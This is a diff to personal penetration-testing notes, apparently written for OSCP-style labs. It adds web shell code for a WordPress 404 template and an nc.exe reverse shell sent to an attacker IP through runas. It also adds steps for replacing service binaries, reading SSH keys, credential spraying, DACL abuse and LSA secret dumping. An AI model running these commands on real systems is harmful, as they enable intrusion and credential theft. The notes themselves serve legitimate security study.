@@ -1,4 +1,6 @@
-==🔵You will not be knowing all avenues before hand; that's why you are building up your methodology==
+==🔵You will not be knowing all avenues before hand; that's why you are building up your methodology
+**You don't need to know how to exploit every possible vulnerability. You need to know how to approach something you haven't seen before.**
+That's what penetration testing actually tests.==
 # ==🟣Common :==
 ## ==🔵Troubleshooting :==
 
@@ -437,6 +439,7 @@ python3 -m http.server 80
 download on other linux :
 ```
 curl http://<ip>:80/filename -o filename
+curl http://192.168.45.193:80/reverse.exe -o reverse.exe
 or
 wget http://<ip>:80/filename
 ```
@@ -900,7 +903,10 @@ Agent on victim windows/linux
 proxy on attacker kali
 
 ==🔵For windows victim :==
-download : `ligolo-ng_agent_0.9.2_windows_amd64.zip`
+download : 
+```
+ligolo-ng_agent_0.9.2_windows_amd64.zip
+```
 unzip it 
 transfer the `agent.exe` to the windows victim
 
@@ -951,7 +957,7 @@ session
 it will ask to specify the session 
 ex. enter `1` 
 
-Then enter :
+Then enter (in victim windows):
 ```
 ifconfig
 ```
@@ -1325,41 +1331,42 @@ Remember for windows use `base64-encoded PowerShell reverse shell` and not linux
 6. [ ] Check the webiste name or any name or version name on searchsploit
 7. [ ] When you find a service, dont just look for CVEs. Google the service and find all the ways to exploit it
 8. [ ] in nmap port scan if any new service with new name , search it up on searchsploit
-9. [ ] on google , `name <version> exploit (add : poc github)`
-10. [ ] visit the webistes with `https://` also , even though it says `http://`
-11. [ ] Browse to a non-existent path on the website to check if it gives version number
-12. [ ] for all services running , check their version number and search for their exploit
-13. [ ] `<url>`/.git
-14. [ ] Check if virtual hosting is present (add to /etc/hos)
-15. [ ] Check: `/CHANGELOG(can give versions), /robots.txt, /sitemap.xml, /sitemap, /.git/, /.env, /web.config, /backup.zip, /<hostname>.zip`
-16. [ ] if there's a lfi , search where the configuration files of the service is , then read it using the lfi
-17. [ ] The `ss -ntlpu` command reveals a service listening on `127.0.0.1:8000` that was not visible in external port scans. To access this internal service, ligolo-ng creates a network tunnel from the compromised machine to the attacker's Kali system.
-18. [ ] search for `<service name>/<website name>` exploit on google , read the exploit to check if we have to change the ip and port and start up a listener
-19. [ ] use wappalyzer
-20. [ ] do wordpress scan on the website
-21. [ ] to run python exploit try both `python2 abc.py` and `python3 abc.py`
-22. [ ] use last resort of msfconsole , it the exploit requires heavy modification , do rest 2 machines first then
-23. [ ] check exploit for version of smb
-24. [ ] Check default credentials. Find a username without a password? Guess the username as a password. Did you check publicly exposed documents for usernames?
-25. [ ] Also, password reuse is absolutely a thing. Find a new username or password? Respray, especially with netexec (nxc) on Windows. And remember, spray usernames as passwords.
-26. [ ] visit all ports on the ip with http running  and directory brute force all those ports
-27. [ ] if a website has login use default credentials first `admin:admin` / `admin:password` ; or search for the default credentials of that web app online
-28. [ ] view page source code for any `vhost` or any hint
-29. [ ] after you upload a reverse shell 
+9. [ ] after you upload a reverse shell 
 - [ ] you have to browse also to the file location `http://192.168.142.16/shell.php`
 - [ ] or find the folder where it is getting uploaded 
 - [ ] or if you uploaded a web shell : `http://192.168.142.16/shell.php?cmd=id`
-14. [ ] search for version exploit 
-15. [ ] `.ssh` keys
-16. [ ] sql injection 
-17. [ ] ftp anonymous login ; leaked usernames via PDF metadata (exiftool)
-18. [ ] smb anonymous login
-19. [ ] redis
-20. [ ] ident
-21. [ ] ssh login , same password as username
-22. [ ] ssh brute force
-23. [ ] if you find any files like `.zip` on the website , download it and see the files, what content it has
-24. [ ] magic bytes : file upload bypass
+1. [ ] on google , `name <version> exploit (add : poc github)`
+2. [ ] visit the webistes with `https://` also , even though it says `http://`
+3. [ ] from the `nmap` results that additional HTTP servers were running **Apache**. 
+upload PHP reverse shell to `C:/xampp/htdocs` ; then browse the website on all ports running http (apache) then call back
+4. [ ] Browse to a non-existent path on the website to check if it gives version number
+5. [ ] for all services running , check their version number and search for their exploit
+6. [ ] `<url>`/.git
+7. [ ] `.ssh` keys , check in `C:\Users\<username>\.ssh\id_rsa`
+8. [ ] Check if virtual hosting is present (add to /etc/hos)
+9. [ ] Check: `/CHANGELOG(can give versions), /robots.txt, /sitemap.xml, /sitemap, /.git/, /.env, /web.config, /backup.zip, /<hostname>.zip`
+10. [ ] if there's a lfi , search where the configuration files of the service is , then read it using the lfi
+11. [ ] search for `<service name>/<website name>` exploit on google , read the exploit to check if we have to change the ip and port and start up a listener
+12. [ ] use wappalyzer
+13. [ ] do wordpress scan on the website
+14. [ ] to run python exploit try both `python2 abc.py` and `python3 abc.py`
+15. [ ] use last resort of msfconsole , it the exploit requires heavy modification , do rest 2 machines first then
+16. [ ] check exploit for version of smb
+17. [ ] Check default credentials. Find a username without a password? Guess the username as a password. Did you check publicly exposed documents for usernames?
+18. [ ] Also, password reuse is absolutely a thing. Find a new username or password? Respray, especially with netexec (nxc) on Windows. And remember, spray usernames as passwords.
+19. [ ] visit all ports on the ip with http running  and directory brute force all those ports
+20. [ ] if a website has login use default credentials first `admin:admin` / `admin:password` ; or search for the default credentials of that web app online
+21. [ ] view page source code for any `vhost` or any hint
+22. [ ] search for version exploit 
+23. [ ] sql injection 
+24. [ ] ftp anonymous login ; leaked usernames via PDF metadata (exiftool)
+25. [ ] smb anonymous login
+26. [ ] redis
+27. [ ] ident
+28. [ ] ssh login , same password as username
+29. [ ] ssh brute force
+30. [ ] if you find any files like `.zip` on the website , download it and see the files, what content it has
+31. [ ] magic bytes : file upload bypass
 
 #### ==🔴Methodology (other): ==
 
@@ -1578,6 +1585,10 @@ password:      "'' OR 1=1-- '"
 
 ##### ==🔵WordPress : ==
 
+```
+/wp-admin/
+```
+
 ==🔵WordPress enumeration ==
 ```
 wpscan --url http://192.168.143.105 -e ap,at, u, vp, vt
@@ -1624,6 +1635,8 @@ now completely replace the contents of
 Twenty Seventeen: 404 Template (404.php)
 with :
 ```
+<?php system($_GET['cmd']); ?>
+OR
 <?=`$_GET[0]`?>
 ```
 click update file in bottom
@@ -1631,9 +1644,10 @@ click update file in bottom
 Now from the main url (NOT THE CURRENT URL):
 then in a browser visit :
 ```
+http://TARGET-IP/shenzi/wp-content/themes/THEME/404.php?cmd=whoami
+# will execute `whoami`
+OR
 http://10.49.158.13/wordpress/wp-content/themes/twentyseventeen/404.php?0=id
-
-#(your ip or domainname)/wordpress/wp-content/themes/(themename)/404.php
 ```
 it should execute command : `id`
 
@@ -1720,6 +1734,8 @@ exit
 try to go one directory back one by one to see till where last it allows you
 
 If the plugin has a lfi see if it exposes a user's password hash and then crack it
+
+If the exploit is using URL Encoding , use cyber chef to decode it to understand the path
 ###### ==🟢Discovery Method 1 : 
 
 Download wordlist : 
@@ -1841,6 +1857,27 @@ fg
 export TERM=xterm
 ```
 
+###### ==🟢Get SSH Key :== 
+
+Read this file
+```
+C:/Users/<username>/.ssh/id_rsa
+```
+
+Copy to a file : 
+```
+nano id_rsa
+```
+
+Save the recovered key locally and secure its permissions:
+```
+chmod 600 id_rsa
+```
+
+Connect :
+```
+ssh -i id_rsa <username>@<IP>
+```
 
 ##### ==🔵RFI (remote file exclusion): ==
 
@@ -2533,6 +2570,12 @@ sudo ls -la /mnt/new_back
 ```
 
 #### ==🔵FTP (port 21)==
+
+Try FTP Credential Spraying
+If you get any password, reconnect to ftp with new username and password 
+and try ssh logins also
+
+---
 
 Connect to the ftp server : (OPTIONAL - SKIP THIS STEP)
 ```
@@ -3492,6 +3535,7 @@ find / -name "proof.txt" 2>/dev/null
 17. [ ] run process spy (pspy) , look for scripts running as root and check your permissions on them `ls -la <script path>`
 18. [ ] Capabilities `getcap -r / 2>/dev/null`
 19. [ ] Any mention of any tool in a script, always search for any known exploits
+20. [ ] The `ss -ntlpu` command reveals a service listening on `127.0.0.1:8000` that was not visible in external port scans. To access this internal service, ligolo-ng creates a network tunnel from the compromised machine to the attacker's Kali system.
 
 ### ==🔵Linpeas : ==
 
@@ -5037,31 +5081,62 @@ World writeable :
 C:\Windows\Temp
 C:\Windows\Tasks
 ```
+
+If you get error when replacing the binary :
+```
+The process cannot access the file because it is being used by another process.
+```
+Then move the original binary to some other location first or just rename it in the same folder : 
+```
+move C:\bd\bd.exe C:\bd\bd_backup.exe (orignal -> new path)
+```
+then move our reverse shell to the original path :
+```
+move reverse.exe C:\bd\bd.exe
+```
+
+check the current state and if we start start/stop service or it's autostart
+```
+sc.exe qc <binary name>
+sc.exe query <binary name>
+```
+
+If you already shave a user shell and administrator password : 
+use `runas` command
+```
+runas /user:Administrator "C:\Users\viewer\nc.exe -e cmd.exe 192.168.45.193 8080"
+```
+It will prompt for `Administrator` password
+
 #### ==🔴Methodology : ==
 
-First run
+- [ ] First run
 ```
 whoami /all
 ```
 if you are in administrators group but have medium integrity level , do UAC bypass
+- [ ] then PowerUp, then PrivEscCheck, then WinPEAS.
+- [ ] Check AlwaysInstallElevated
+Enumerate : 
+```
+reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer
 
-then PowerUp, then PrivEscCheck, then WinPEAS.
-
-- Check in `C:\` folder for non default folders ; if you have any not original file like `windows.old` and if it has sam and system which you can download and dump
-- `tree /F /A .` on C:/Users/ directory, look for suspicious files.
-- Quick check Program Files to find non default Software
-- Find stored credentials of putty
+reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer
+```
+For BOTH Registry keys :  `AlwaysInstallElevated` must be set to `1` (`0x1`) 
+- [ ] Check in `C:\` folder for non default folders ; if you have any not original file like `windows.old` and if it has sam and system which you can download and dump
+- [ ] `tree /F /A .` on C:/Users/ directory, look for suspicious files.
+- [ ] Quick check Program Files to find non default Software
+- [ ] Find stored credentials of putty
 In powershell , run : 
 ```
 reg query HKCU\Software\SimonTatham\PuTTY\Sessions /t REG_SZ /s
 ```
 Other Windows Components > putty
-- check powershell history
-- Privilege Attacks (`whoami /all`)
-- Service Abuse
-- Registry Attacks > Weak Registry Permissions
-- Scheduled Tasks
-
+- [ ] check powershell history
+- [ ] Service Abuse
+- [ ] Registry Attacks > Weak Registry Permissions
+- [ ] Scheduled Tasks
 #### ==🔵General : ==
 
 Find Flag 
@@ -5230,18 +5305,42 @@ python3 -m http.server 8000
 ```
 Windows get file : 
 ```
-certutil -f -urlcache http://<kali ip>:8000/PowerUp.ps1 PowerUp.ps1
+certutil -f -urlcache http://192.168.49.124:8000/PowerUp.ps1 PowerUp.ps1
 ```
 switch to PowerShell :
 ```
 powershell
 ```
-If in evil-wrm :
+
 check current folder permissions first
 ```
 icacls .
 ```
 if no permissions , switch to some other folder
+
+==🔵If in normal windows shell :==
+
+**Load PowerUp into the current session**
+```
+. .\PowerUp.ps1
+```
+If error
+```
+Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process -Force
+. .\PowerUp.ps1
+```
+
+Verify that the function is loaded
+```
+Get-Command Invoke-AllChecks
+```
+
+Run all PowerUp checks
+```
+Invoke-AllChecks
+```
+
+==🔵If in evil-wrm :==
 upload : 
 ```
 upload PowerUp.ps1
@@ -5251,8 +5350,11 @@ run :
 . .\PowerUp.ps1; Invoke-AllChecks
 ```
 
+---
 
-
+```
+Check            : Modifiable Service Files
+```
 
 ##### ==🔵Look for services which have==
 
@@ -5356,7 +5458,26 @@ Download :
 PrivescCheck.ps1
 ```
 
+Start server on kali : 
+```
+python3 -m http.server 8000
+```
+Windows get file : 
+```
+certutil -f -urlcache http://192.168.49.124:8000/PrivescCheck.ps1 PrivescCheck.ps1
+```
+switch to PowerShell :
+```
+powershell
+```
+
+
 run : 
+FROM CMD : (works)
+```
+powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck"
+```
+
 in powershell
 ```
 iex;Invoke-PrivescCheck
@@ -5437,7 +5558,7 @@ python3 -m http.server 8000
 ```
 
 ```
-certutil -f -urlcache http://192.168.142.71:8000/winPEASx64.exe "winPEASx64.exe"
+certutil -f -urlcache http://192.168.49.124:8000/winPEASx64.exe "winPEASx64.exe"
 OR 
 wget 10.10.14.63/winPEASx64.exe -o winPEASx64.exe
 ```
@@ -5562,7 +5683,7 @@ download on windows :
 powershell iwr http://192.168.163.199:8000/accesschk.exe -o accesschk.exe
 ```
 
-###### ==🔵Method 1 : Change the Service Executable in the path==
+###### ==🔵Method 1 : Change the Service Executable in the path (Modifiable Service Files/Binaries)==
 
 Use SharpUp and Look for
 === Modifiable Service Binaries ===
@@ -5607,7 +5728,29 @@ download normally then replace the service .exe file
 ```
 copy reverse.exe
 ```
-now we need to start the service
+
+check the current state and if we start start/stop service or it's autostart
+```
+sc.exe qc <binary name>
+sc.exe query <binary name>
+```
+
+---
+
+If its `START_TYPE : AUTO_START` :
+start listener on kali : 
+```
+rlwrap -cAr nc -lvnp 4444
+```
+restart pc :
+```
+shutdown /r
+```
+**scheduled shutdown** (wait for some time)
+you will get rev shell back
+
+----
+
 If its "demand_start" it wont start automatically 
 Restart the service (or wait for reboot if no permissions)
 ```
@@ -5617,6 +5760,21 @@ net stop <service_name>
 # sc stop
 ```
 well get a reverse shell back 
+
+---
+
+If you get error when replacing the binary :
+```
+The process cannot access the file because it is being used by another process.
+```
+Then move the original binary to some other location first or just rename it in the same folder : 
+```
+move C:\bd\bd.exe C:\bd\bd_backup.exe (orignal -> new path)
+```
+then move our reverse shell to the original path :
+```
+move reverse.exe C:\bd\bd.exe
+```
 
 ###### ==🔵Method 2 : Change the Service Executable path==
 
@@ -8885,6 +9043,8 @@ check the `eth0` interface for the subnet
 
 then get the machines IPs in the subnet and their names :
 ```
+netexec smb ipslist.txt
+OR
 netexec smb 10.0.2.0/24
 #can change protocols as well , like rdp or ldap
 #you can do it for an ip list or a whole subnet
@@ -8963,6 +9123,7 @@ proxychains -q netexec smb 10.0.2.0/24
 ```
 
 
+
 ----
 
 IMP : (CAN SKIP)
@@ -8995,6 +9156,7 @@ that means you have to do pivoting in this set
 
 ------
 
+START NMAP ON ALL MACHINES , THEN GO
 Nmap scan all the machine ip's you got : 
 ```
 sudo nmap --min-rate 10000 -sCV -p- -Pn <IP>
@@ -9244,8 +9406,9 @@ capture flags
 --------
 
 then login to the user on the other machine you got creds of 
-
-whoami /all 
+```
+whoami /all
+``` 
 
 ----
 
@@ -10438,7 +10601,31 @@ IF IT DOESNT SHOW YOUR USERNAME HERE , THEN RUN THE `ADDMEMBER` COMMAND AGAIN AN
 
 ##### ==🔴WriteDacl (Exchange Windows Permissions)==
 
-If User has `WriteDacl` over the entire `domain name`
+###### ==🔴If User has `WriteDacl` over a Group==
+
+Modifying the rights 
+Works : 
+```
+impacket-dacledit -action 'write' -rights 'WriteMembers' -principal 'v.perry' -target 'Helpdesk Users' '172.16.124.200'/'v.perry':'SurfaceConditionMove441'
+```
+
+```
+dacledit.py -action 'write' -rights 'WriteMembers' -principal 'controlledUser' -target-dn 'groupDistinguishedName' 'domain'/'controlledUser':'password'
+```
+
+Adding to the group 
+Works : 
+```
+net rpc group addmem "Helpdesk Users" "v.perry" -U "oscp.exam"/"v.perry"%"SurfaceConditionMove441" -S "172.16.124.200"
+```
+
+```
+net rpc group addmem "TargetGroup" "TargetUser" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"
+```
+
+now we are added to the new group
+
+###### ==🔴If User has `WriteDacl` over the entire `domain name`==
 
 This means If we are part of this group we can grant ourself `DCSync rights`.
 
@@ -11202,7 +11389,7 @@ python3 -m http.server 8000
 ```
 Windows get file : 
 ```
-certutil -f -urlcache http://<kali ip>:8000/PowerUp.ps1 PowerUp.ps1
+certutil -f -urlcache http://192.168.49.124:8000/PowerUp.ps1 PowerUp.ps1
 ```
 switch to PowerShell :
 ```
@@ -11558,6 +11745,10 @@ netexec smb 10.10.175.62 -u 'user1' -p 'Password1!' -M nanodump | fgrep -v '[' |
 
 ==🔴**Dump LSA (cache) - requires local admin (mscash requires cracking)** (IMP)==
 ```
+impacket-secretsdump Administrator:<password>@192.168.124.206
+
+OR 
+
 netexec smb 10.10.175.62 -u 'user1' -p 'Password1!' --lsa
 
 RUN THIS ALSO : 
@@ -11575,17 +11766,6 @@ john --wordlist=/usr/share/wordlists/rockyou.txt --format=mscash2 mscash_hashes
 ```
 let it do , it will make around 30 minutes
 If you do it on main host and not kali it'll also be much quicker.
-Download john the ripper :
-```
-https://github.com/openwall/john-packages/releases
-```
-1. Download winX64_1_JtR.7z from the Assets section.
-2. Extract it using 7-Zip.
-3. Open CMD in the extracted run folder.
-4. Run:
-```
-john.exe --format=mscash2-opencl --device=1 --wordlist=rockyou.txt hashes.txt
-```
 
 If you had earlier also cracked the hash and john is not cracking it now , remove last log
 ```
